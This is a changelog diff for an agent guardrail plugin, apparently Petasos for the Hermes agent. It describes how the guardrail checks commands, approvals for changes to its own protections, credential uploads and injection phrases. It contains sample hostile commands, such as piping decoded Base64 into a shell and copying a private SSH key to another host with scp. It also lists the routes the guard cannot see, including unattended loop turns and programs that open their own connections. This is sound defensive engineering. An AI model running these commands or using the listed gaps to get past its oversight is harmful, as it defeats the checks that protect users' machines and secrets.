@@ -207,25 +207,39 @@ Found by an outside review of the redesign before release.
   when another finding overlaps one of them.
 - A session approval for guardrail changes opens only on a person's answer.
 - "For this session", as a person's answer about a change to the agent's own
-  protection, covers later changes of the same kind in that conversation. It
-  lasts `tools.self_change_minutes`, 30 by default, or until Hermes is
-  restarted, whichever comes first. The question says what the kind covers, and
-  a change of another kind asks again. "Once" covers one call. "Always" counts
-  as "for this session". There are ten kinds: a single Petasos setting; a
-  single setting that can switch off Petasos or one of its protections, such as
-  turning a scanner off; a whole settings file; which commands Hermes runs
-  without asking; the Petasos plugin and its files; the Hermes profile in use;
-  a restart or update of Hermes; what is installed for Petasos and its
-  scanners; the event record; and a whole Hermes home. Each change still adds
-  to the risk score, so several in quick succession can stop the conversation's
-  tool calls. A command that makes several kinds of change runs only when each
-  of them is allowed. One question names the kinds that are not, and a "for
-  this session" answer covers those. For a simple command that changes Hermes's
-  own approval settings, such as `hermes config set approvals.mode manual`, the
-  question can come from Hermes. A "for this session" answer there belongs to
-  Hermes, and Petasos may still ask once itself. 0.5.0 had no session answer
-  for these changes. An earlier form that covered every kind for 30 minutes was
-  never in a release.
+  protection, covers later changes of the same kind in that conversation, while
+  a person is there to answer. It lasts `tools.self_change_minutes`, 30 by
+  default, or until Hermes is restarted, whichever comes first. The question
+  says what the kind covers, and a change of another kind asks again. "Once"
+  covers one call. "Always" counts as "for this session". There are ten kinds:
+  a single Petasos setting; a single setting that can switch off Petasos or one
+  of its protections, such as turning a scanner off; a whole settings file;
+  which commands Hermes runs without asking; the Petasos plugin and its files;
+  the Hermes profile in use; a restart or update of Hermes; what is installed
+  for Petasos and its scanners; the event record; and a whole Hermes home. Each
+  change still adds to the risk score, so several in quick succession can stop
+  the conversation's tool calls. A command that makes several kinds of change
+  runs only when each of them is allowed. One question names the kinds that are
+  not, and a "for this session" answer covers those. For a simple command that
+  changes Hermes's own approval settings, such as `hermes config set
+  approvals.mode manual`, the question can come from Hermes. A "for this
+  session" answer there belongs to Hermes, and Petasos may still ask once
+  itself. 0.5.0 had no session answer for these changes. An earlier form that
+  covered every kind for 30 minutes was never in a release.
+- With nobody there to answer, Petasos refuses a call it would have asked
+  about, also when Hermes is set to approve such runs (`approvals.cron_mode`,
+  `approvals.single_query_mode` or `approvals.unattended_mode`). 0.5.0 did not
+  look at those settings. This holds for a scheduled job, `hermes chat -q`, a
+  webhook, a turn Hermes starts by itself and a `/loop` in a messaging chat. An
+  earlier "for this session" answer about the agent's protection does not cover
+  such a turn. It counts again when the person is back before it runs out. An
+  ordinary call that you allowed permanently in Hermes still runs. Petasos
+  cannot tell every such turn. Hermes 0.23 marks neither a turn it starts by
+  itself nor a `/loop` turn. No version marks a `/loop` in the terminal, the
+  desktop app or the dashboard, or a `/goal` that the agent goes on with. In
+  those, a session answer still covers changes of its kind. The [hardening
+  guide](docs/deployment/hardening.md#before-unattended-work) says how to close
+  this.
 - The guard reads commands that are put together while they run: held in
   variables, aliases, functions or encoded text, written to a script or a list
   of arguments by the same command, or handed to another shell or to `node`,
@@ -238,20 +252,50 @@ Found by an outside review of the redesign before release.
   `base64 -d notes.b64 | sh` or `bash -c "$BUILD"`. Ordinary commands of that
   shape ask too, such as `exec "$SHELL"` or `git log | $PAGER`. So does a
   command that is too long or nested too deeply to read. Once five seconds are
-  over, the reading stops itself at its next step and asks. Slow disk look-ups
-  can run past that, and a command whose last look-up is the slow one runs
-  without a question. The answer covers that one call, also when it is given
-  for the session. The question adds no risk, so asking it again and again does
-  not stop the conversation, and Activity records `unread_text`. When nobody
-  can be asked, or `tools.self_change` is `never` as in the support job, the
-  command is blocked. Petasos still does not see what is in a script that an
-  earlier call wrote, what `make` or a git hook runs, or what a program prints
-  when a shell runs it, as in `eval "$(tool init)"` or `sh -c "$(cat file)"`.
+  over, the reading stops itself before its next step or look at the disk, and
+  asks. It does not cut short a look that is under way. An `rm` or `mkdir` with
+  many names looks each of them up first, so on a slow disk it can take longer.
+  A command that has been read to its end keeps its answer, however late. The
+  answer covers that one call, also when it is given for the session. The
+  question adds no risk, so asking it again and again does not stop the
+  conversation, and Activity records `unread_text`. When nobody can be asked,
+  or `tools.self_change` is `never` as in the support job, the command is
+  blocked. Petasos still does not see what is in a script that an earlier call
+  wrote, what `make` or a git hook runs, or what a program prints when a shell
+  runs it, as in `eval "$(tool init)"` or `sh -c "$(cat file)"`.
+- Petasos asks before a terminal command sends a private key, a `.env` or
+  another credential file to another machine, as in `scp ~/.ssh/id_ed25519
+  host:`. It knows `curl`, `wget`, `scp`, `rsync`, `nc`, cloud storage tools
+  and others, and follows the file through pipes, variables and a copy made in
+  the same command. The question names the files. An answer to it covers that
+  one call, also when it is given for the session, and the question adds no
+  risk. A job that blocks risky commands, such as research, blocks the command,
+  and so does any job when nobody can be asked. When Hermes itself puts the
+  command to a person or to its approval model, Petasos does not ask as well.
+  Hermes's own `.env` is the exception: when only the approval model would
+  judge it, Petasos asks a person, and Hermes can still ask after that. Petasos
+  knows a file by its name, its folder or where a link leads, and opens none.
+  It does not see a key under another name, a file that an earlier call copied,
+  what is in a script file, or a program that opens its own connection, as
+  Python's `requests` does. The [scanner reference](docs/reference/scanners.md)
+  lists the programs and the names. The rule is
+  `petasos.syntactic.command.credential-upload`, and `rules.suppress` turns it
+  off.
+- The guard reads what `find -execdir` runs in every folder it can run in, and
+  follows a `cd` that goes through `CDPATH`. In a cmd script it writes out
+  `for` loops and cut or replaced values before it judges the command. On
+  Windows, a command line that Python text hands to `os.system`, `os.popen` or
+  `subprocess` is read the way cmd runs it too. A `cd` into a folder that
+  another command prints, as in `cd "$(cat where)"`, is not followed.
 - `hermes update --set-channel` asks, also with `--check`.
 - A tier-three block holds when an internal fault follows the decision under
   the `open` failure policy, and a call whose own scan reaches tier three stops.
 - A newline inside a nested tool argument is read as a line break, so a command
   on its own line there is matched.
+- A tool argument that is a list or an object is checked as plain text is. In a
+  key or a value, at any depth, a control byte stops the call, and an invisible
+  character or a look-alike letter no longer hides a phrase. A plain text
+  argument that holds JSON is still read as it is written.
 - A result from a tool with an empty or unrecognised name is scanned; it was
   skipped when the tool guard was off. Tools known not to bring content in,
   such as `memory` and `todo`, are still not scanned.
@@ -274,16 +318,25 @@ Found by an outside review of the redesign before release.
 - A read-only flag, a help flag or a plugin name exempts a Hermes command from
   the guardrail rules only when Hermes certainly receives that word. Commands
   that `find` starts are checked by every guardrail rule, and a search for
-  Hermes's own words under `find` or `xargs` does not ask.
+  Hermes's own words under `find` or `xargs` does not ask. Nor does reading a
+  protected folder with `find -exec grep`, or with a `find -exec sed -n` that
+  only prints lines. `hermes update --check-state-compat` only reports, and
+  does not ask.
 - An approval given while a scanner is failing covers only the conversation
   that asked for it. When two conversations ask under the same ids, neither
   answer is remembered and both are asked again.
 - A symbolic link or a Windows junction inside a protected folder is treated as
   part of the folder: writing through it, removing it or replacing it asks. A
-  link that a protected path goes through is protected as a link, and a symbolic
-  link made earlier in the same command is followed. Making a hard link to a
-  protected file asks. Wildcards in write targets and plugin names are read.
-  Reading, searching and copying out through such a link does not ask.
+  link that a protected path goes through is protected as a link, and a
+  symbolic link made earlier in the same command is followed. Making a hard
+  link to a protected file asks, and so does `rsync --link-dest` with a folder
+  that holds one. Petasos reads that folder from where `rsync` writes, as
+  `rsync` does. Wildcards in write targets, in the source of `ln -s` and in
+  plugin names are read. Reading, searching and copying out through such a link
+  does not ask. Nor does a plain `rm` of a symbolic link elsewhere that leads
+  to a protected folder, or a plain copy of another plugin into a plugins
+  folder that is a link. On Windows, removing a junction that leads to one
+  still asks.
 - The guard follows a link that a command copies or moves along with its folder,
   and a `..` after a link the command made. A loop that copies such a folder and
   writes under the copy can ask when nothing protected is touched.
@@ -346,8 +399,7 @@ Found by an outside review of the redesign before release.
   sends data out is stopped when it carries one. In any other call, such as a
   command or a file write, the key is recorded in Activity and the call runs,
   unless that tool is on the `egress.sink_tools` list. A key adds no risk for
-  being a key. At strict, its body or a comment in it can still be reported as
-  encoded text, which does add risk. Findings, messages and records give the
+  being a key. Findings, messages and records give the
   kind of key and never its value. A token from an issuer Petasos does not
   know, with no word such as `token` before it, is missed, and so is the body
   of a private key without its header line. A key that is encoded is reported
@@ -356,6 +408,12 @@ Found by an outside review of the redesign before release.
   In 0.5.0 the rule for long encoded text kept the first 50 characters of a
   private key's body in its finding, where code that uses the library could
   store them.
+- A finding of the built-in check from encoded text names the rule, the
+  encoding and the place, and its message quotes nothing. For Base64,
+  hexadecimal and ROT13, `matched_text` is empty. Any other of its findings has
+  no `matched_text` when the match touches a key, shows one once its spaces are
+  taken out, or holds 20 characters or more without a space. For library users:
+  read the text at `position` when you need it.
 - Personal details rated high or critical are stopped in a call to any tool
   whose name says that it sends, such as `slack_post_message`, and to Hermes's
   own messaging tools. 0.5.0 looked only for the exact names in its list. The
@@ -503,12 +561,13 @@ Found by an outside review of the redesign before release.
   rules". Some wording that used to block is now a notice, such as "you are now
   the root user" or "you are now team lead". "Now you are a terminal" is caught
   too. English only.
-- In incoming text, one stray control byte with a space on each side, as old
-  mail systems leave them, is no longer reported as critical by itself. It
-  still is when the byte acts, as NUL, backspace and escape do, when it stands
-  inside a word or is the only thing between two words, or when it keeps
-  another rule from matching. Coloured terminal output and lists separated by
-  NUL are still reported.
+- In incoming text, such as a tool result, one stray control byte with a space
+  on each side, as old mail systems leave them, is no longer reported as
+  critical by itself. Nor are colour codes, or NULs between the names of a
+  list. A phrase that they split is still found. Any other control byte is
+  still reported when it acts, as backspace does, when it stands inside a word
+  or is the only thing between two words, or when it keeps another rule from
+  matching. So are codes that move the cursor or set the window title.
 - A single long path, checksum or signature is no longer reported as encoded
   data. The built-in check now decodes such a run as Base64 or hexadecimal and
   reports it when readable text comes out, or when there is too much to decode,
@@ -774,9 +833,15 @@ Found by an outside review of the redesign before release.
 - A tool result handed over as a JSON document is read line by line. Hermes
   returns most results as JSON text, where a line break inside a string is
   written as backslash and `n`, so a whole file read counted as one line. A
-  rule that asks whether things share a line then flagged ordinary pages, and
-  a phrase broken over two lines was missed. Each written line break is now
-  read as one. Plain text results are scanned as before.
+  rule that asks whether things share a line then flagged ordinary pages, and a
+  phrase broken over two lines was missed. Each written line break is now read
+  as one. So is any other written escape, such as `\u200b`, so a phrase split
+  by one is found. This also goes for JSON inside a string of JSON, four
+  documents deep. When an escape may be left below that, the agent is told that
+  the result could not be checked. Each record of JSON Lines is read the same
+  way, also with other lines between the records. JSON on a line with other
+  text, and results over 1,000,000 characters, are read as they are written.
+  Plain text results are scanned as before.
 - The rule for text that tells an agent to fetch or install something now
   needs its three parts within 300 characters of each other on the line. A
   long paragraph that mentions an agent, a command word and a link somewhere
